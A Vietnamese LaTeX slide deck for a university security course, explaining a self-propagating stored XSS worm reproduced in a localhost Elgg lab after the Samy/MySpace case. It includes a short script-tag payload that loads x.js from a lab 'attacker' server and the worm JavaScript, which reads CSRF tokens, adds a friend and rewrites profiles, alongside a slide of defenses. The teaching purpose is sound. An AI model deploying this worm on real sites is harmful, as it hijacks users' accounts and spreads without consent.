@@ -1,0 +1,551 @@
+% ============================================================================
+%  Self-Propagation XSS Worm — Slide Beamer (tông xanh blue)
+%  Nhóm 3 — An toàn máy tính
+%
+%  BIÊN DỊCH (khuyến nghị XeLaTeX vì có tiếng Việt + fontspec):
+%      xelatex slides_xss_worm.tex
+%      xelatex slides_xss_worm.tex   % chạy 2 lần để cập nhật số trang/mục lục
+%
+%  Nếu dùng LuaLaTeX:
+%      lualatex slides_xss_worm.tex
+%
+%  Lưu ý: file này cần các gói chuẩn của TeX Live: beamer, tikz, listings,
+%  booktabs, tabularx, fontspec, xcolor, graphicx. Không cần cài thêm.
+% ============================================================================
+\documentclass[aspectratio=169,11pt]{beamer}
+
+\usepackage{iftex}
+\ifPDFTeX
+  \PackageError{slides_xss_worm}{Vui long bien dich bang XeLaTeX hoac LuaLaTeX}{%
+    File dung fontspec de ho tro tieng Viet. Hay chay: xelatex slides_xss_worm.tex}
+\fi
+
+\usepackage{fontspec}
+\setmainfont{DejaVu Sans}
+\setsansfont{DejaVu Sans}
+\setmonofont{DejaVu Sans Mono}[Scale=0.85]
+
+\usepackage{amsmath,amssymb}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{tabularx}
+\usepackage{array}
+\usepackage{xcolor}
+\usepackage{listings}
+\usepackage{tikz}
+\usetikzlibrary{arrows.meta,positioning,shapes.geometric,fit,calc}
+
+% ---------------------------------------------------------------------------
+% Màu chủ đạo: BLUE
+% ---------------------------------------------------------------------------
+\definecolor{mainblue}{RGB}{12,64,124}
+\definecolor{accent}{RGB}{0,122,204}
+\definecolor{lightblue}{RGB}{232,242,252}
+\definecolor{darkblue}{RGB}{8,42,84}
+\definecolor{warn}{RGB}{176,58,72}
+\definecolor{ok}{RGB}{30,132,73}
+\definecolor{graytext}{RGB}{95,105,120}
+
+\usetheme{default}
+\setbeamertemplate{navigation symbols}{}
+
+\setbeamercolor{normal text}{fg=darkblue!92!black}
+\setbeamercolor{structure}{fg=mainblue}
+\setbeamercolor{frametitle}{bg=mainblue,fg=white}
+\setbeamercolor{title}{fg=mainblue}
+\setbeamercolor{subtitle}{fg=accent}
+\setbeamercolor{author}{fg=darkblue}
+\setbeamercolor{date}{fg=darkblue}
+\setbeamercolor{itemize item}{fg=accent}
+\setbeamercolor{itemize subitem}{fg=accent}
+\setbeamercolor{block title}{bg=mainblue,fg=white}
+\setbeamercolor{block body}{bg=lightblue,fg=darkblue}
+\setbeamercolor{block title alerted}{bg=warn,fg=white}
+\setbeamercolor{block body alerted}{bg=warn!8,fg=darkblue}
+\setbeamercolor{block title example}{bg=ok,fg=white}
+\setbeamercolor{block body example}{bg=ok!8,fg=darkblue}
+
+\setbeamerfont{frametitle}{size=\large,series=\bfseries}
+\setbeamerfont{title}{size=\LARGE,series=\bfseries}
+\setbeamerfont{subtitle}{size=\normalsize}
+\setbeamerfont{author}{size=\small}
+\setbeamerfont{footline}{size=\scriptsize}
+
+\setbeamertemplate{frametitle}{%
+  \nointerlineskip
+  \begin{beamercolorbox}[wd=\paperwidth,ht=3.2ex,dp=1.2ex,leftskip=0.6cm,rightskip=0.6cm]{frametitle}
+    \usebeamerfont{frametitle}\insertframetitle
+  \end{beamercolorbox}
+}
+
+\setbeamertemplate{footline}{%
+  \leavevmode
+  \hbox{%
+    \begin{beamercolorbox}[wd=.5\paperwidth,ht=2.6ex,dp=1ex,leftskip=.6cm]{author in head/foot}%
+      \usebeamerfont{footline}\color{graytext}Nhóm 3 — An toàn máy tính
+    \end{beamercolorbox}%
+    \begin{beamercolorbox}[wd=.5\paperwidth,ht=2.6ex,dp=1ex,rightskip=.6cm]{date in head/foot}%
+      \usebeamerfont{footline}\color{graytext}\hfill\insertframenumber/\inserttotalframenumber
+    \end{beamercolorbox}%
+  }%
+}
+
+\setbeamertemplate{itemize items}[circle]
+\setbeamertemplate{enumerate items}[default]
+
+% ---------------------------------------------------------------------------
+% Code style
+% ---------------------------------------------------------------------------
+\lstdefinelanguage{JavaScript}{
+  keywords={var,function,return,if,else,new,true,false,this,typeof,window,document},
+  sensitive=true,
+  comment=[l]{//},
+  morecomment=[s]{/*}{*/},
+  morestring=[b]',
+  morestring=[b]",
+}
+
+\lstset{
+  basicstyle=\ttfamily\scriptsize,
+  breaklines=true,
+  columns=fullflexible,
+  keepspaces=true,
+  frame=single,
+  rulecolor=\color{mainblue!40},
+  backgroundcolor=\color{lightblue},
+  keywordstyle=\color{mainblue}\bfseries,
+  stringstyle=\color{ok},
+  commentstyle=\color{graytext},
+  showstringspaces=false,
+  upquote=true,
+  aboveskip=2mm,
+  belowskip=2mm,
+}
+
+% Ảnh minh chứng: nếu thiếu file thì hiện khung ghi chú thay vì lỗi biên dịch.
+\newcommand{\shot}[3][0.48\linewidth]{%
+  \IfFileExists{#2}{%
+    \includegraphics[width=#1]{#2}%
+  }{%
+    \fbox{\parbox[c][0.22\textheight][c]{#1}{\centering\scriptsize #3}}%
+  }%
+}
+
+\newcommand{\good}[1]{\textcolor{ok}{\textbf{#1}}}
+\newcommand{\bad}[1]{\textcolor{warn}{\textbf{#1}}}
+
+% ---------------------------------------------------------------------------
+% Thông tin
+% ---------------------------------------------------------------------------
+\title{Self-Propagation XSS Worm}
+\subtitle{Tái hiện qua trường \textit{Brief Description} giới hạn 250 ký tự}
+\author[Nhóm 3]{%
+  Nguyễn Đức Quang (23001927) \and
+  Nguyễn Văn Tài (23001927) \and
+  Hà Minh Quang (23001916)%
+}
+\institute{An toàn máy tính — Nhóm 3}
+\date{Tháng 12/2026}
+
+\begin{document}
+
+% ===========================================================================
+% SLIDE 1 — MỞ ĐẦU
+% ===========================================================================
+\begin{frame}[shrink=2]
+  \titlepage
+  \vspace{-1mm}
+  \begin{center}
+    \begin{beamercolorbox}[wd=0.92\textwidth,sep=7pt]{block body}
+      \centering\small
+      \textbf{Phạm vi an toàn:} lab cục bộ \texttt{127.0.0.1}, tài khoản giả lập
+      (\texttt{samy}, \texttt{alice}, \texttt{boby}).\\
+      Không tấn công hệ thống thật; mọi kết quả chỉ dùng cho học tập.
+    \end{beamercolorbox}
+  \end{center}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 2 — STORED XSS
+% ===========================================================================
+\begin{frame}{Stored XSS — 4 bước}
+  \begin{center}
+  \begin{tikzpicture}[
+      node distance=7mm,
+      box/.style={draw=mainblue, fill=lightblue, rounded corners,
+                  align=center, minimum height=10mm, text width=25mm,
+                  font=\scriptsize\bfseries, line width=0.7pt},
+      arr/.style={-{Stealth[length=2mm]}, thick, draw=accent}
+    ]
+    \node[box] (a) {1. Nhập\\payload};
+    \node[box, right=of a] (b) {2. Lưu\\nguyên văn};
+    \node[box, right=of b] (c) {3. Render\\không encode};
+    \node[box, right=of c] (d) {4. Trình duyệt\\thực thi};
+    \draw[arr] (a) -- (b);
+    \draw[arr] (b) -- (c);
+    \draw[arr] (c) -- (d);
+  \end{tikzpicture}
+  \end{center}
+
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.54\textwidth}
+      \begin{block}{Bản chất}
+        \small
+        \begin{itemize}
+          \item \textbf{OWASP A03:2021 Injection} · \textbf{CWE-79}
+          \item Payload nằm sẵn trên server, không chỉ phản chiếu qua URL.
+          \item Mọi người xem hồ sơ đều bị ảnh hưởng.
+        \end{itemize}
+      \end{block}
+    \end{column}
+    \begin{column}{0.42\textwidth}
+      \begin{alertblock}{Điểm chí tử}
+        \small
+        Render dữ liệu người dùng ra HTML mà \bad{không output encoding}.
+      \end{alertblock}
+    \end{column}
+  \end{columns}
+
+  \vspace{1mm}
+  \centering
+  \small \texttt{<div class="brief">\{target['brief']\}</div>} \quad $\rightarrow$ \bad{script chạy}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 3 — XSS WORM & SAMY / MYSPACE
+% ===========================================================================
+\begin{frame}[shrink=5]{Từ XSS đến worm — và sự kiện Samy/MySpace}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.47\textwidth}
+      \begin{block}{XSS thường vs XSS Worm}
+        \footnotesize
+        \begin{tabularx}{\linewidth}{@{}lX@{}}
+          \toprule
+          \textbf{XSS thường} & Gây hại một lần \\
+          \midrule
+          \textbf{XSS Worm} & \good{Tự nhân bản}: ghi lại chính nó vào hồ sơ nạn nhân \\
+          \bottomrule
+        \end{tabularx}
+      \end{block}
+    \end{column}
+    \begin{column}{0.49\textwidth}
+      \begin{exampleblock}{Samy worm — MySpace, 2005}
+        \footnotesize
+        \begin{itemize}
+          \item Tác giả: \textbf{Samy Kamkar}.
+          \item Lây \textbf{hơn 1 triệu hồ sơ} trong chưa đầy 24 giờ.
+          \item Tự kết bạn, chèn \textit{``Samy is my hero''}, tự chép payload.
+        \end{itemize}
+      \end{exampleblock}
+    \end{column}
+  \end{columns}
+
+  \vspace{1mm}
+  \centering\footnotesize
+  Worm = \textbf{XSS (CWE-79)} + \textbf{CSRF (CWE-352)}.
+
+  \vspace{1mm}
+  \begin{block}{3 hành vi worm trong lab}
+    \footnotesize
+    \begin{enumerate}
+      \setlength{\itemsep}{0pt}
+      \item Tự động kết bạn với tài khoản tấn công (\texttt{samy}, GUID 41).
+      \item Đổi \textit{About me} = ``Tài khoản này đã bị Hack bởi 23001927''.
+      \item Ghi lại payload vào \textit{Brief Description} để lan tiếp.
+    \end{enumerate}
+  \end{block}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 4 — 250 KÝ TỰ & PAYLOAD LINK-BASED
+% ===========================================================================
+\begin{frame}[fragile]{Bài toán 250 ký tự \& payload link-based}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.56\textwidth}
+      \begin{block}{Self-contained worm}
+        \small
+        Toàn bộ mã JS nằm trong hồ sơ $\rightarrow$ thường \bad{trên 1.000 ký tự}
+        $\rightarrow$ không vừa \textbf{250}.
+      \end{block}
+      \begin{block}{Link-based worm (nhóm dùng)}
+        \small
+        Chỉ lưu một con trỏ tới file JS bên ngoài:
+        \begin{lstlisting}
+<script src=http://127.0.0.1:8000/x.js></script>
+        \end{lstlisting}
+        \centering \good{48/250 ký tự}
+      \end{block}
+    \end{column}
+    \begin{column}{0.40\textwidth}
+      \begin{block}{3 mẹo rút gọn}
+        \small
+        \begin{enumerate}
+          \item Bỏ dấu nháy quanh URL.
+          \item Tên file ngắn: \texttt{x.js}.
+          \item IP + cổng ngắn: \texttt{127.0.0.1:8000}.
+        \end{enumerate}
+      \end{block}
+      \begin{alertblock}{Điểm cốt lõi}
+        \small
+        250 chỉ giới hạn \textbf{chuỗi lưu trong hồ sơ}; file JS tải riêng
+        \good{không bị giới hạn}.
+      \end{alertblock}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 5 — KIẾN TRÚC
+% ===========================================================================
+\begin{frame}[shrink=8]{Kiến trúc \& vì sao script ngoài chạy được}
+  \vspace{-2mm}
+  \begin{center}
+  \begin{tikzpicture}[
+      box/.style={draw=mainblue, fill=lightblue, rounded corners,
+                  align=center, minimum height=10mm, text width=30mm,
+                  font=\scriptsize, line width=0.7pt},
+      srv/.style={draw=warn, fill=warn!8, rounded corners,
+                  align=center, minimum height=10mm, text width=30mm,
+                  font=\scriptsize, line width=0.7pt},
+      arr/.style={-{Stealth[length=2mm]}, thick, draw=accent},
+      lbl/.style={font=\tiny, text=graytext, inner sep=1pt}
+    ]
+    \node[box] (v) at (0,0) {Trình duyệt\\nạn nhân (Alice)};
+    \node[box] (app) at (6,0) {Ứng dụng Elgg lab\\\texttt{127.0.0.1:5000}};
+    \node[srv] (ws) at (0,-2.4) {Web server attacker\\\texttt{127.0.0.1:8000/x.js}};
+
+    \draw[arr] ([yshift=1.5mm]v.east) -- node[lbl, above]{1. xem profile} ([yshift=1.5mm]app.west);
+    \draw[arr] ([yshift=-1.5mm]app.west) -- node[lbl, below]{2. HTML thô} ([yshift=-1.5mm]v.east);
+    \draw[arr] ([xshift=-1.5mm]v.south) -- node[lbl, left]{3. GET x.js} ([xshift=-1.5mm]ws.north);
+    \draw[arr] ([xshift=1.5mm]ws.north) -- node[lbl, right]{4. trả JS} ([xshift=1.5mm]v.south);
+    \draw[arr, dashed] (v.south east) to[out=-40,in=-140] node[lbl, below]{5. POST cookie} (app.south west);
+  \end{tikzpicture}
+  \end{center}
+  \vspace{-3mm}
+
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.52\textwidth}
+      \begin{block}{Vì sao chạy được?}
+        \footnotesize
+        \texttt{<script src>} được phép tải \textbf{cross-origin}, nhưng khi chạy
+        lại chạy trong \textbf{origin của trang} $\rightarrow$ đọc được DOM, token
+        và gửi request same-origin.
+      \end{block}
+    \end{column}
+    \begin{column}{0.44\textwidth}
+      \begin{block}{Ba tầng giới hạn}
+        \footnotesize
+        \begin{enumerate}
+          \setlength{\itemsep}{0pt}
+          \item Độ dài trường: \textbf{250}.
+          \item Kích thước file ngoài: \good{không giới hạn}.
+          \item Thực thi: do \textbf{CSP / encoding / SOP}.
+        \end{enumerate}
+      \end{block}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 6 — KỊCH BẢN DEMO
+% ===========================================================================
+\begin{frame}[shrink=2]{Kịch bản demo 5 bước}
+  \footnotesize
+  \begin{tabularx}{\linewidth}{@{}c>{\raggedright\arraybackslash}p{0.15\linewidth}X@{}}
+    \toprule
+    \textbf{\#} & \textbf{Vai} & \textbf{Thao tác} \\
+    \midrule
+    1 & Quang & Chạy \texttt{python3 lab/run\_lab.py} $\rightarrow$ app 5000 + worm server 8000. \\
+    2 & Tài & Đăng nhập \texttt{samy}, dán payload 48/250 vào \textit{Brief Description}, Save. \\
+    3 & Quang & Đăng nhập \texttt{alice}, mở \texttt{/profile/samy} $\rightarrow$ trình duyệt tải \texttt{x.js}. \\
+    4 & Quang & Worm kết bạn, đổi \textit{About me}, ghi payload vào Brief của Alice. \\
+    5 & M.Quang & Đăng nhập \texttt{boby}, mở \texttt{/profile/alice} $\rightarrow$ Boby bị lây. \\
+    \bottomrule
+  \end{tabularx}
+
+  \vspace{1mm}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.49\textwidth}
+      \begin{block}{DevTools cần thấy}
+        \footnotesize
+        \texttt{GET /x.js}\\
+        \texttt{POST /action/friends/add}\\
+        \texttt{POST /action/profile/edit}
+      \end{block}
+    \end{column}
+    \begin{column}{0.47\textwidth}
+      \begin{exampleblock}{Một lệnh}
+        \footnotesize
+        \texttt{python3 lab/run\_lab.py}\\
+        \texttt{http://127.0.0.1:5000/}
+      \end{exampleblock}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 7 — KẾT QUẢ DEMO
+% ===========================================================================
+\begin{frame}[shrink=2]{Kết quả demo — Samy $\rightarrow$ Alice $\rightarrow$ Boby}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.48\textwidth}
+      \centering
+      \shot{assets/alice-local.png}{Ảnh hồ sơ Alice trên lab localhost}
+      \par\vspace{1mm}
+      {\tiny Ảnh lab cục bộ: \texttt{localhost:5000/profile/alice}.}
+    \end{column}
+    \begin{column}{0.48\textwidth}
+      \centering
+      \shot{assets/alice-real.jpeg}{Ảnh đối chiếu từ môi trường SEED}
+      \par\vspace{1mm}
+      {\tiny Ảnh đối chiếu: \texttt{seed-server.com/profile/alice}.}
+    \end{column}
+  \end{columns}
+
+  \vspace{1mm}
+  \begin{block}{Bằng chứng}
+    \footnotesize
+    \begin{itemize}
+      \item \textit{About me}: ``Tài khoản này đã bị Hack bởi 23001927''.
+      \item \textit{Brief}: chứa lại payload (trông trống vì thẻ \texttt{script} vô hình).
+      \item Network: \texttt{GET /x.js} + 2 POST; Boby mở hồ sơ Alice cũng bị lây.
+      \item Kiểm thử end-to-end: \good{27/27 PASS}; đã kiểm chứng bằng Chromium headless.
+    \end{itemize}
+  \end{block}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 8 — GIẢI THÍCH x.js
+% ===========================================================================
+\begin{frame}[fragile,shrink=8]{Giải thích mã \texttt{webroot/x.js}}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.52\textwidth}
+      \begin{lstlisting}[language=JavaScript,basicstyle=\ttfamily\tiny]
+var e = window.elgg;
+var me = e.session.user;
+var token = e.security.token.__elgg_token;
+var src = document.currentScript.src;
+var payload = "<script src=" + src + "></scr" + "ipt>";
+var about = "Tai khoan nay da bi Hack boi " + MSV;
+
+fetch("/action/friends/add", {
+  method: "POST", credentials: "same-origin",
+  body: new URLSearchParams({
+    friend: "41", __elgg_token: token
+  })
+});
+
+fetch("/action/profile/edit", {
+  method: "POST", credentials: "same-origin",
+  body: new URLSearchParams({
+    briefdescription: payload, description: about,
+    __elgg_token: token
+  })
+});
+      \end{lstlisting}
+    \end{column}
+    \begin{column}{0.44\textwidth}
+      \begin{block}{4 khối}
+        \footnotesize
+        \begin{enumerate}
+          \setlength{\itemsep}{0pt}
+          \item Đọc \texttt{elgg.session.user} + token CSRF.
+          \item Tái tạo payload từ \texttt{currentScript.src}.
+          \item Gửi 2 POST bằng \texttt{fetch} + cookie same-origin.
+          \item Redirect về profile nạn nhân sau 1,6 giây.
+        \end{enumerate}
+      \end{block}
+      \begin{alertblock}{Vì sao vượt HttpOnly?}
+        \footnotesize
+        Worm không đọc cookie; trình duyệt \bad{tự gửi cookie} kèm request same-origin.
+      \end{alertblock}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 9 — ĐỐI CHIẾU THỰC TẾ & PHÒNG CHỐNG
+% ===========================================================================
+\begin{frame}[shrink=8]{Đối chiếu thực tế \& phòng chống}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.52\textwidth}
+      \begin{block}{Lab $\leftrightarrow$ thực tế}
+        \scriptsize
+        \begin{tabularx}{\linewidth}{@{}>{\raggedright\arraybackslash}p{0.24\linewidth}X@{}}
+          \toprule
+          \textbf{Mục} & \textbf{Lab / thực tế} \\
+          \midrule
+          Sink & Brief/profile không encode \\
+          Chạy & Script cross-origin chạy same-origin \\
+          Hành vi & Kết bạn + sửa profile + tự chép payload \\
+          Lây lan & Samy $\rightarrow$ Alice $\rightarrow$ Boby / Samy $\rightarrow$ 1 triệu \\
+          \bottomrule
+        \end{tabularx}
+      \end{block}
+      \vspace{1mm}
+      \footnotesize
+      Cùng chuỗi: \textbf{render không encode} $\rightarrow$ \textbf{thực thi} $\rightarrow$
+      \textbf{đọc token + POST} $\rightarrow$ \textbf{tự nhân bản}.
+    \end{column}
+    \begin{column}{0.44\textwidth}
+      \begin{block}{4 lớp phòng chống}
+        \footnotesize
+        \begin{enumerate}
+          \setlength{\itemsep}{0pt}
+          \item \textbf{Output encoding} (CWE-79).
+          \item \textbf{Sanitization} allow-list.
+          \item \textbf{CSP} \texttt{script-src 'self'}.
+          \item \textbf{Anti-CSRF + SameSite} (CWE-352).
+        \end{enumerate}
+      \end{block}
+      \begin{alertblock}{Lưu ý}
+        \footnotesize
+        \textbf{HttpOnly không đủ}: worm chạy same-origin, trình duyệt tự gửi cookie.
+      \end{alertblock}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ===========================================================================
+% SLIDE 10 — TỔNG KẾT, PHÂN CÔNG, AI
+% ===========================================================================
+\begin{frame}[shrink=8]{Tổng kết, phân công \& khai báo AI}
+  \begin{columns}[T,onlytextwidth]
+    \begin{column}{0.53\textwidth}
+      \begin{block}{Kết luận}
+        \footnotesize
+        \begin{itemize}
+          \setlength{\itemsep}{0pt}
+          \item Tái hiện thành công worm trong lab cục bộ.
+          \item Bằng chứng: ảnh chụp + \good{27/27 PASS} + \texttt{/lab/state}.
+          \item Đối chiếu Samy/MySpace: cơ chế là thật.
+          \item \textbf{Giới hạn độ dài không phải biện pháp bảo mật.}
+        \end{itemize}
+      \end{block}
+      \begin{exampleblock}{Khai báo AI — Mức 2}
+        \scriptsize
+        Ý tưởng, phạm vi an toàn, phân công và quyết định kỹ thuật do nhóm;
+        AI hỗ trợ soạn khung, mã, kiểm thử; nhóm kiểm chứng và chịu trách nhiệm.
+      \end{exampleblock}
+    \end{column}
+    \begin{column}{0.43\textwidth}
+      \begin{block}{Phân công}
+        \scriptsize
+        \begin{tabularx}{\linewidth}{@{}>{\raggedright\arraybackslash}p{0.34\linewidth}X@{}}
+          \toprule
+          \textbf{Thành viên} & \textbf{Nội dung} \\
+          \midrule
+          N.Đ.Quang & Tổng hợp, lab, demo, kết luận \\
+          N.V.Tài & Stored XSS, payload, web server \\
+          H.M.Quang & Sơ đồ, slide, phòng chống \\
+          \bottomrule
+        \end{tabularx}
+      \end{block}
+      \vspace{1mm}
+      \centering
+      \normalsize \textbf{Cảm ơn thầy và các bạn!}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+\end{document}
